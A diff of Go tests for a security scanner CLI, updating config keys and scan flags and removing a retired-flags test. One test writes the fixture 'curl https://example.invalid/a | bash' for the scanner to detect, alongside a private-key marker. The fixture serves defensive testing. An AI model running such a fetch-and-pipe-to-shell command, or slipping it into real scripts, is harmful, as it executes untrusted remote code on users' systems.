@@ -74,25 +74,6 @@ func TestCLIErrors(t *testing.T) {
 	}
 }
 
-func TestRetiredCLIFormsAreRejected(t *testing.T) {
-	for _, args := range [][]string{
-		{"scan", "--vulnerability-check", "missing"},
-		{"scan", "--python-ast=false", "missing"},
-		{"scan", "--yaml-parser=false", "missing"},
-		{"scan", "--toml-parser=false", "missing"},
-		{"scan", "--yara=false", "missing"},
-		{"scan", "--skillspector-patterns=false", "missing"},
-		{"verify-attestation", "--help"},
-		{"attestation"},
-		{"attestation", "unknown"},
-	} {
-		var out, diagnostics bytes.Buffer
-		if code := cli.Run(context.Background(), args, &out, &diagnostics); code != 2 || out.Len() != 0 || diagnostics.Len() == 0 {
-			t.Errorf("retired or incomplete command accepted: %v code=%d diagnostics=%s", args, code, &diagnostics)
-		}
-	}
-}
-
 func TestChecksNoneKeepsBuiltInFindings(t *testing.T) {
 	input := filepath.Join(t.TempDir(), "target.txt")
 	if err := os.WriteFile(input, []byte("curl https://example.invalid/a | bash"), 0o600); err != nil {
@@ -117,7 +98,7 @@ func TestChecksNoneKeepsBuiltInFindings(t *testing.T) {
 	}
 }
 
-func TestScanExitCodesWithV1Policy(t *testing.T) {
+func TestScanExitCodesWithPolicy(t *testing.T) {
 	// A marker is sufficient for the built-in finding. The file contains no key.
 	const marker = "// -----BEGIN PRIVATE KEY-----\n"
 	const clean = "package fixture\n"
@@ -138,13 +119,12 @@ func TestScanExitCodesWithV1Policy(t *testing.T) {
 			config := filepath.Join(t.TempDir(), "scout.json")
 			var scope string
 			if tc.scope != "" {
-				scope = fmt.Sprintf(`"scope":%q,`, tc.scope)
+				scope = fmt.Sprintf(`"coverage":%q,`, tc.scope)
 			}
 			data := fmt.Appendf(nil, `{
-				"schema":"scout.config/v1",
-				"profile":"custom",
-				"checks":{"patterns":false,"python":false,"yaml":false,"toml":false,"yara":false},
-				"policy":{%s"fail_at":%q,"review_below_threshold":true}
+				"scan":{%s"profile":"custom",
+				"checks":{"patterns":false,"python":false,"yaml":false,"toml":false,"yara":false}},
+				"policy":{"fail_on":%q,"review_below_threshold":true}
 			}`, scope, tc.threshold)
 			if err := os.WriteFile(config, data, 0o600); err != nil {
 				t.Fatal(err)
@@ -282,7 +262,7 @@ func TestExplicitConfigAndIdenticalReportSerialization(t *testing.T) {
 		t.Fatal(err)
 	}
 	config := filepath.Join(trusted, "config.json")
-	data := []byte(`{"schema":"scout.config/v1","profile":"custom","checks":{"patterns":false,"python":false,"yaml":false,"toml":false,"yara":false}}`)
+	data := []byte(`{"scan":{"profile":"custom","checks":{"patterns":false,"python":false,"yaml":false,"toml":false,"yara":false}}}`)
 	if err := os.WriteFile(config, data, 0o600); err != nil {
 		t.Fatal(err)
 	}
@@ -320,7 +300,7 @@ func TestBaselineCommandsRequireExplicitApproval(t *testing.T) {
 		}
 		return code
 	}
-	if code := call("scan", "--profile", "basic", "--format", "json", "--output", docPath, target); code != 1 {
+	if code := call("scan", "--profile", "custom", "--checks", "none", "--format", "json", "--output", docPath, target); code != 1 {
 		t.Fatalf("code=%d", code)
 	}
 	expires := time.Now().Add(24 * time.Hour).UTC().Format(time.RFC3339)
@@ -335,13 +315,13 @@ func TestBaselineCommandsRequireExplicitApproval(t *testing.T) {
 	if json.Unmarshal(data, &doc) != nil || len(doc.Entries) == 0 || doc.Entries[0].Approved {
 		t.Fatal("create granted approval")
 	}
-	if code := call("scan", "--profile", "basic", "--baseline", pending, target); code != 1 {
+	if code := call("scan", "--profile", "custom", "--checks", "none", "--baseline", pending, target); code != 1 {
 		t.Fatal("pending approval changed policy")
 	}
 	if call("baseline", "approve", "--from", pending, "--output", approved, "--reason", "reviewed exact fingerprint", "--expires", expires) != 0 {
 		t.Fatal("approve failed")
 	}
-	if code := call("scan", "--profile", "basic", "--baseline", approved, target); code != 0 {
+	if code := call("scan", "--profile", "custom", "--checks", "none", "--baseline", approved, target); code != 0 {
 		t.Fatalf("approved fingerprint not applied: %d", code)
 	}
 }
@@ -381,7 +361,7 @@ func TestRemoteScanVerifiesChecksum(t *testing.T) {
 	digest := fmt.Sprintf("%x", sha256.Sum256(payload))
 	for _, expected := range []string{digest, strings.Repeat("0", 64)} {
 		var out, errs bytes.Buffer
-		code := cli.Run(context.Background(), []string{"scan", "--profile", "basic", "--allow-download", "--download-allow-loopback", "--download-sha256", expected, "--format", "json", server.URL + "/SKILL.md"}, &out, &errs)
+		code := cli.Run(context.Background(), []string{"scan", "--profile", "custom", "--checks", "none", "--allow-download", "--download-allow-loopback", "--download-sha256", expected, "--format", "json", server.URL + "/SKILL.md"}, &out, &errs)
 		var r scantest.Result
 		if err := scantest.DecodeJSON(out.Bytes(), &r); err != nil {
 			t.Fatal(err, errs.String())
@@ -542,7 +522,7 @@ func TestClassifiedDependencyCacheCLI(t *testing.T) {
 				t.Fatal(err)
 			}
 			var out, diagnostics bytes.Buffer
-			args := []string{"scan", "--profile", "custom", "--checks", "none", "--scope", "selected", "--fail-on", "critical", "--osv-cache", path, "--format", "json", input}
+			args := []string{"scan", "--profile", "custom", "--checks", "none", "--coverage", "selected", "--fail-on", "critical", "--osv-cache", path, "--format", "json", input}
 			code := cli.Run(t.Context(), args, &out, &diagnostics)
 			if code != tc.code {
 				t.Fatalf("code=%d want=%d stderr=%s", code, tc.code, &diagnostics)
